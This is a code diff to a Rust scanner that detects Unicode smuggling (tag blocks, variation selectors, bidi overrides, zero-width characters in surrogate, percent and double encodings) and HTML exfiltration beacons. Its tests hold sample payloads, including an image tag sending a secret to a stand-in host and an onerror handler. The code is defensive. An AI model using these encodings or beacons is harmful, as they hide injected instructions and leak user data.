@@ -461,8 +461,38 @@ fn try_unicode_escape(bytes: &[u8], start: usize, rep: &mut ControlReport) -> Op
     let n1 = hex_nibble(*bytes.get(body.saturating_add(1))?)?;
     let n2 = hex_nibble(*bytes.get(body.saturating_add(2))?)?;
     let n3 = hex_nibble(*bytes.get(body.saturating_add(3))?)?;
-    let val = (n0 << 12) | (n1 << 8) | (n2 << 4) | n3;
-    let next_idx = body.saturating_add(4);
+    let mut val = (n0 << 12) | (n1 << 8) | (n2 << 4) | n3;
+    let mut next_idx = body.saturating_add(4);
+    // Join JSON/JS UTF-16 surrogate pairs (`\uD800..\uDBFF\uDC00..\uDFFF`).
+    if (0xD800..=0xDBFF).contains(&val)
+        && bytes.get(next_idx) == Some(&b'\\')
+        && matches!(bytes.get(next_idx.saturating_add(1)), Some(b'u' | b'U'))
+    {
+        let low_body = next_idx.saturating_add(2);
+        if let (Some(l0), Some(l1), Some(l2), Some(l3)) = (
+            bytes.get(low_body).copied().and_then(hex_nibble),
+            bytes
+                .get(low_body.saturating_add(1))
+                .copied()
+                .and_then(hex_nibble),
+            bytes
+                .get(low_body.saturating_add(2))
+                .copied()
+                .and_then(hex_nibble),
+            bytes
+                .get(low_body.saturating_add(3))
+                .copied()
+                .and_then(hex_nibble),
+        ) {
+            let low = (l0 << 12) | (l1 << 8) | (l2 << 4) | l3;
+            if (0xDC00..=0xDFFF).contains(&low) {
+                val = 0x10000_u32
+                    .saturating_add(val.saturating_sub(0xD800) << 10)
+                    .saturating_add(low.saturating_sub(0xDC00));
+                next_idx = low_body.saturating_add(4);
+            }
+        }
+    }
     record_encoded_scalar(rep, val, bytes, next_idx, false);
     Some(next_idx)
 }
@@ -509,6 +539,13 @@ fn try_percent_escape(bytes: &[u8], start: usize, rep: &mut ControlReport) -> Op
             let b3 = parse_pct_byte(bytes, start.saturating_add(9))?;
             if b1 == 0xA0 && matches!(b2, 0x80 | 0x81) && matches!(b3, 0x80..=0xBF) {
                 rep.tag_block_count = rep.tag_block_count.saturating_add(1);
+                return Some(start.saturating_add(12));
+            }
+            if b1 == 0xA0
+                && ((matches!(b2, 0x84..=0x86) && matches!(b3, 0x80..=0xBF))
+                    || (b2 == 0x87 && matches!(b3, 0x80..=0xAF)))
+            {
+                rep.variation_smuggling_count = rep.variation_smuggling_count.saturating_add(1);
                 return Some(start.saturating_add(12));
             }
             None
@@ -719,6 +756,26 @@ fn is_exfil_image_url(url: &[u8]) -> bool {
     false
 }
 
+/// Match an HTML attribute `name`, optional ASCII whitespace, `=`, and optional
+/// ASCII whitespace, returning the byte index where the attribute value starts.
+fn match_html_attr(bytes: &[u8], start: usize, lim: usize, name: &[u8]) -> Option<usize> {
+    if !starts_ci(bytes, start, name) {
+        return None;
+    }
+    let mut pos = start.saturating_add(name.len());
+    while pos < lim && bytes.get(pos).is_some_and(u8::is_ascii_whitespace) {
+        pos = pos.saturating_add(1);
+    }
+    if bytes.get(pos) != Some(&b'=') {
+        return None;
+    }
+    pos = pos.saturating_add(1);
+    while pos < lim && bytes.get(pos).is_some_and(u8::is_ascii_whitespace) {
+        pos = pos.saturating_add(1);
+    }
+    Some(pos)
+}
+
 fn scan_html_tag_exfil(bytes: &[u8], start: usize, rep: &mut ControlReport) {
     const MAX_LOOK: usize = 512;
     let tag_is_img = starts_ci(bytes, start.saturating_add(1), b"img")
@@ -753,16 +810,18 @@ fn scan_html_tag_exfil(bytes: &[u8], start: usize, rep: &mut ControlReport) {
             .get(j.saturating_sub(1))
             .is_some_and(|c| c.is_ascii_whitespace() || matches!(*c, b'"' | b'\'' | b'/'));
         if prev_sep {
-            for attr in [b"src=".as_slice(), b"href=", b"action=", b"formaction="] {
-                if starts_ci(bytes, j, attr) {
-                    let mut v_s = j.saturating_add(attr.len());
+            for attr in [b"src".as_slice(), b"href", b"action", b"formaction"] {
+                if let Some(mut v_s) = match_html_attr(bytes, j, lim, attr) {
                     let quote = bytes.get(v_s).copied().filter(|&c| c == b'"' || c == b'\'');
                     if quote.is_some() {
                         v_s = v_s.saturating_add(1);
+                        while v_s < lim && bytes.get(v_s).is_some_and(u8::is_ascii_whitespace) {
+                            v_s = v_s.saturating_add(1);
+                        }
                     }
                     if is_exec_uri(bytes, v_s) {
                         rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
-                    } else if (tag_is_img || tag_is_script) && attr == b"src=" {
+                    } else if (tag_is_img || tag_is_script) && attr == b"src" {
                         let mut v_e = v_s;
                         while v_e < lim {
                             let Some(&c) = bytes.get(v_e) else {
@@ -783,9 +842,9 @@ fn scan_html_tag_exfil(bytes: &[u8], start: usize, rep: &mut ControlReport) {
                     }
                 }
             }
-            if starts_ci(bytes, j, b"onerror=")
-                || starts_ci(bytes, j, b"onload=")
-                || starts_ci(bytes, j, b"srcdoc=")
+            if match_html_attr(bytes, j, lim, b"onerror").is_some()
+                || match_html_attr(bytes, j, lim, b"onload").is_some()
+                || match_html_attr(bytes, j, lim, b"srcdoc").is_some()
             {
                 rep.exfil_beacon_count = rep.exfil_beacon_count.saturating_add(1);
             }
@@ -1456,6 +1515,8 @@ fn scan_raw_b64_and_hex_carriers(raw: &str, depth: u8, rep: &mut ControlReport) 
         if let Ok(decoded_str) = core::str::from_utf8(slice) {
             let unfolded_inner =
                 crate::prepass::decoder::decode_boundary_preserving_lookalikes(decoded_str).ok();
+            let controls_inner =
+                crate::prepass::decoder::decode_boundary_preserving_controls(decoded_str).ok();
             let check_str = unfolded_inner.as_deref().unwrap_or(decoded_str);
             if looks_like_text_payload(decoded_str) || looks_like_text_payload(check_str) {
                 let mut inner_rep = scan_controls_decoded(decoded_str);
@@ -1467,6 +1528,17 @@ fn scan_raw_b64_and_hex_carriers(raw: &str, depth: u8, rep: &mut ControlReport) 
                         .mixed_script_homoglyph_count
                         .max(u_rep.mixed_script_homoglyph_count);
                     inner_rep.merge(u_rep);
+                    inner_rep.mixed_script_homoglyph_count = max_hg;
+                }
+                if let Some(ref c) = controls_inner
+                    && c != decoded_str
+                    && unfolded_inner.as_deref() != Some(c.as_str())
+                {
+                    let c_rep = scan_controls_decoded(c);
+                    let max_hg = inner_rep
+                        .mixed_script_homoglyph_count
+                        .max(c_rep.mixed_script_homoglyph_count);
+                    inner_rep.merge(c_rep);
                     inner_rep.mixed_script_homoglyph_count = max_hg;
                 }
                 rep.merge(inner_rep);
@@ -1618,13 +1690,19 @@ fn scan_controls_inner(raw: &str, require_esc_introducer: bool) -> ControlReport
 #[must_use]
 pub fn scan_controls_with_prepass(raw: &str, kind: crate::prepass::Prepass) -> ControlReport {
     let mut rep = scan_controls(raw);
-    let unfolded = if matches!(
+    let is_decode_prepass = matches!(
         kind,
         crate::prepass::Prepass::DecodeV4
             | crate::prepass::Prepass::DecodeV5
             | crate::prepass::Prepass::DecodeV6
-    ) {
+    );
+    let unfolded = if is_decode_prepass {
         crate::prepass::decoder::decode_boundary_preserving_lookalikes(raw).ok()
+    } else {
+        None
+    };
+    let controls_preserved = if is_decode_prepass {
+        crate::prepass::decoder::decode_boundary_preserving_controls(raw).ok()
     } else {
         None
     };
@@ -1636,6 +1714,17 @@ pub fn scan_controls_with_prepass(raw: &str, kind: crate::prepass::Prepass) -> C
             .mixed_script_homoglyph_count
             .max(u_rep.mixed_script_homoglyph_count);
         rep.merge(u_rep);
+        rep.mixed_script_homoglyph_count = max_hg;
+    }
+    if let Some(ref c) = controls_preserved
+        && c != raw
+        && unfolded.as_deref() != Some(c.as_str())
+    {
+        let c_rep = scan_controls_decoded(c);
+        let max_hg = rep
+            .mixed_script_homoglyph_count
+            .max(c_rep.mixed_script_homoglyph_count);
+        rep.merge(c_rep);
         rep.mixed_script_homoglyph_count = max_hg;
     }
     if matches!(
@@ -1897,5 +1986,67 @@ mod tests {
              ![Photo](https://cdn.example.org/hero.png?w=800&q=80&auto=format)",
         );
         assert!(!benign.any());
+    }
+
+    #[test]
+    fn catches_surrogates_percent_vs_double_encoded_controls_invisibles_and_spaced_html_attr() {
+        // C-04: UTF-16 surrogate pairs for Tag Block (`U+E0049`) and Variation Selector (`U+E0110`).
+        let surr_tag_raw = scan_controls(r"\udb40\udc49");
+        assert!(surr_tag_raw.tag_block_count >= 1);
+        assert!(surr_tag_raw.high_confidence_alarm());
+
+        let surr_tag_pre =
+            scan_controls_with_prepass(r"\udb40\udc49", crate::prepass::Prepass::DecodeV6);
+        assert!(surr_tag_pre.tag_block_count >= 1);
+
+        let surr_vs_raw = scan_controls(r"\udb40\udd10");
+        assert!(surr_vs_raw.variation_smuggling_count >= 1);
+        assert!(surr_vs_raw.high_confidence_alarm());
+
+        let surr_vs_pre =
+            scan_controls_with_prepass(r"\udb40\udd10", crate::prepass::Prepass::DecodeV6);
+        assert!(surr_vs_pre.variation_smuggling_count >= 1);
+
+        // C-04: Percent-encoded Variation Selector (`%F3%A0%84%90` = `U+E0110`).
+        let pct_vs_raw = scan_controls("%F3%A0%84%90");
+        assert!(pct_vs_raw.variation_smuggling_count >= 1);
+        let pct_vs_pre =
+            scan_controls_with_prepass("%F3%A0%84%90", crate::prepass::Prepass::DecodeV6);
+        assert!(pct_vs_pre.variation_smuggling_count >= 1);
+
+        // C-04: Double-encoded bidi overrides & tag block preserved across multi-layer decode.
+        for dbl_bidi in ["%25E2%2580%25AE", "&amp;#x202e;"] {
+            let rep = scan_controls_with_prepass(dbl_bidi, crate::prepass::Prepass::DecodeV6);
+            assert!(
+                rep.bidi_override_count >= 1,
+                "expected bidi_override_count >= 1 for {dbl_bidi}"
+            );
+            assert!(rep.high_confidence_alarm());
+        }
+        let dbl_tag =
+            scan_controls_with_prepass("&amp;#xe0049;", crate::prepass::Prepass::DecodeV6);
+        assert!(dbl_tag.tag_block_count >= 1);
+
+        // C-04: Encoded invisible characters (`&#x200b;&#x200b;`, `\u200b\u200b`, `%E2%80%8B%E2%80%8B`).
+        for enc_inv in [
+            "&#x200b;&#x200b;",
+            r"\u200b\u200b",
+            "%E2%80%8B%E2%80%8B",
+            "a&#x200b;b",
+        ] {
+            let rep = scan_controls_with_prepass(enc_inv, crate::prepass::Prepass::DecodeV6);
+            assert!(
+                rep.invisible_smuggling_count >= 1,
+                "expected invisible_smuggling_count >= 1 for {enc_inv}"
+            );
+            assert!(rep.strict_alarm());
+        }
+
+        // C-05: HTML5 optional ASCII whitespace around `=` in exfil attributes.
+        let spaced_img = scan_controls(r#"<img src = "https://example.com/?secret=1">"#);
+        assert!(spaced_img.exfil_beacon_count >= 1);
+        assert!(spaced_img.high_confidence_alarm());
+        let spaced_ev = scan_controls(r#"<img src=x onerror = "alert(1)">"#);
+        assert!(spaced_ev.exfil_beacon_count >= 1);
     }
 }
